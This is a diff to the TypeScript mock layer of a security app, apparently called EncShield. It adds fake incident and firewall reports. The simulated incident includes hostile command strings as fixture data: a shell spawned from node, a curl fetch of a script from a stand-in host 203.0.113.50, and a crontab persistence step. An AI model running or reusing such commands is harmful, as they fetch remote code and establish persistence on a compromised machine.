@@ -412,6 +412,69 @@ export async function mockInvoke<T>(command: string, args: Record<string, unknow
           { browser: "Safari", status: "needsAccess", detail: "macOS protects Safari's history: give EncShield Full Disk Access in System Settings › Privacy & Security to include it." },
         ],
       } as T;
+    case "get_live_report": {
+      const t = Date.now() - 4 * 60_000;
+      const ref = (pid: number, name: string, exe: string, cmd: string) => ({ pid, name, exe, cmd });
+      const flag = (code: string, message: string) => ({ code, severity: "high" as const, message });
+      return {
+        supported: true,
+        running: true,
+        stats: { startedAtMs: Date.now() - 3_600_000, intervalMs: 100, ticks: 36_000, processesChecked: 2_841, avgTickUs: 900, maxTickUs: 7_400, services: 6, lastSocketReadMs: Date.now() - 1_500 },
+        incidents: [
+          {
+            id: "mock-1",
+            startedAtMs: t,
+            lastAtMs: t + 9_200,
+            severity: "high",
+            title: "node started sh",
+            summary: "node accepts connections from other machines and just started a shell or downloader. If you didn't cause this, it may have been exploited (remote code execution).",
+            origin: ref(5120, "node", "/usr/local/bin/node", "node /srv/app/server.js"),
+            suspect: ref(31877, "sh", "/bin/sh", "sh -c id; uname -a"),
+            preexisting: false,
+            steps: [
+              { atMs: t, kind: "trigger", pid: 31877, process: "sh", detail: "sh -c id; uname -a", flags: [{ code: "shell-from-network-service", severity: "medium", message: "sh was started by node, which accepts connections from other machines: this is what remote code execution looks like" }] },
+              { atMs: t + 40, kind: "recon", pid: 31878, process: "id", detail: "id", flags: [] },
+              { atMs: t + 70, kind: "recon", pid: 31879, process: "uname", detail: "uname -a", flags: [] },
+              { atMs: t + 6_100, kind: "download", pid: 31902, process: "curl", detail: "curl -s http://203.0.113.50/k.sh", flags: [flag("download-and-run", "Downloads a script and runs it in one command")] },
+              { atMs: t + 6_900, kind: "connect", pid: 31902, process: "curl", detail: "Connected to 203.0.113.50 port 80", flags: [] },
+              { atMs: t + 9_200, kind: "persist", pid: 31930, process: "crontab", detail: "crontab /tmp/.c", flags: [] },
+            ],
+          },
+        ],
+        error: null,
+      } as T;
+    }
+    case "run_live_self_test":
+      return 4242 as T;
+    case "get_firewall_report": {
+      const rule = (id: string, action: "allow" | "block", findings: { level: "info" | "warn" | "risk"; message: string }[] = [], origin = "user") => ({
+        id, name: id.split("/").pop()!.replace(/\.app$/, ""), direction: "in", action, enabled: true, program: id, protocol: null, ports: null, remote: null, profiles: null, origin, findings,
+      });
+      return {
+        os: "macos", backend: "macOS Application Firewall", available: true, enabled: true, rulesLoaded: true, readNeedsAdmin: false, canEdit: true,
+        capabilities: { byProgram: true, byPort: false, outbound: false, remote: false, programRequired: true },
+        note: "macOS rules are per program and decide whether it may accept incoming connections. Outgoing traffic isn't filtered by the built-in firewall.",
+        error: null,
+        settings: [
+          { id: "firewall", label: "Firewall", value: "On", level: null, hint: null, fixable: false },
+          { id: "stealth", label: "Stealth mode", value: "Off", level: "warn", hint: "Off: this Mac answers pings and port probes, so scanners on the network can find it.", fixable: true },
+          { id: "blockall", label: "Block all incoming", value: "Off", level: null, hint: null, fixable: false },
+          { id: "signed", label: "Allow downloaded signed apps", value: "Automatically", level: "info", hint: "Any signed app you download can accept incoming connections without asking.", fixable: false },
+        ],
+        rules: [
+          rule("/Users/me/Downloads/helper", "allow", [{ level: "risk", message: "Runs from a temporary, shared or downloads folder, yet may accept connections from other machines." }, { level: "warn", message: "Not code-signed: nobody vouches for this program, and it may accept incoming connections." }]),
+          rule("/Applications/OldTool.app", "allow", [{ level: "warn", message: "The program is no longer on disk; this rule is left over and can be removed." }]),
+          rule("/opt/homebrew/bin/node", "allow", [{ level: "info", message: "Signed without a developer identity (normal for local builds and Homebrew tools)." }]),
+          rule("/Applications/Docker.app", "allow"),
+          rule("/Applications/Torrent.app", "block"),
+          rule("/usr/libexec/sharingd", "allow", [], "system"),
+        ],
+      } as T;
+    }
+    case "add_firewall_rule":
+    case "remove_firewall_rule":
+    case "fix_firewall_setting":
+      return undefined as T;
     case "start_site_watch":
     case "stop_site_watch":
       return undefined as T;
